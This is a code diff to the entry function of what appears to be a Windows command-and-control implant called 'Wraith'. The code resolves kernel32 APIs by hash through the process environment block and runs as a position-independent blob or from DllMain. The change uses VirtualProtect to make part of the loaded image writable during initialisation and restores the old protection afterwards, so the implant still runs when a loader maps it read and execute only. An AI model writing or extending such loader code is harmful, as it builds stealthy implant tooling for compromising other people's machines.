@@ -25,17 +25,38 @@ SEC_DATA BYTE AgentConfig[] = CONFIG_BYTES;
  *  entry, through our own thread started from DllMain or at offset zero
  *  of the flat pic blob.
  *
- *  the instance lives on the heap. everything the blob writes after init
- *  goes to heap memory which keeps the flat pic build running on read
- *  only mappings
+ *  the instance lives on the heap. the only writes into the image itself
+ *  happen while this function runs, so a loader that hands us read +
+ *  execute only still works: the writable span the extractor baked into
+ *  the entry stub gets flipped to readwrite for the duration of the init
+ *  and back to the original protection afterwards. no page that holds
+ *  code ever gets a writable protection.
  */
 VOID WraithMain(
     IN PVOID ModuleInst,
-    IN PVOID Reserved
+    IN UINT64 DataOffset,
+    IN UINT64 DataLength
 ) {
+    BOOL ( WINAPI *VirtualProtectFn ) ( PVOID, SIZE_T, DWORD, PDWORD ) = NULL;
     PVOID ( WINAPI *LocalAllocFn ) ( UINT, SIZE_T ) = NULL;
+    PVOID  Kernel32    = NULL;
+    DWORD  OldProtect  = 0;
+    BOOL   Flipped     = FALSE;
 
-    LocalAllocFn = LdrFunctionAddr( LdrModulePeb( H_MODULE_KERNEL32 ), H_FUNC_LOCALALLOC );
+    Kernel32 = LdrModulePeb( H_MODULE_KERNEL32 );
+    if ( ! Kernel32 ) {
+        return;
+    }
+
+    if ( DataLength > 0 ) {
+        VirtualProtectFn = LdrFunctionAddr( Kernel32, H_FUNC_VIRTUALPROTECT );
+        if ( VirtualProtectFn != NULL &&
+             VirtualProtectFn( ( PBYTE ) ModuleInst + DataOffset, ( SIZE_T ) DataLength, PAGE_READWRITE, &OldProtect ) ) {
+            Flipped = TRUE;
+        }
+    }
+
+    LocalAllocFn = LdrFunctionAddr( Kernel32, H_FUNC_LOCALALLOC );
     if ( ! LocalAllocFn ) {
         return;
     }
@@ -48,6 +69,10 @@ VOID WraithMain(
     CommandsInit();
 
     WraithInit( ModuleInst );
+
+    if ( Flipped ) {
+        VirtualProtectFn( ( PBYTE ) ModuleInst + DataOffset, ( SIZE_T ) DataLength, OldProtect, &OldProtect );
+    }
 
     WraithRoutine();
 }
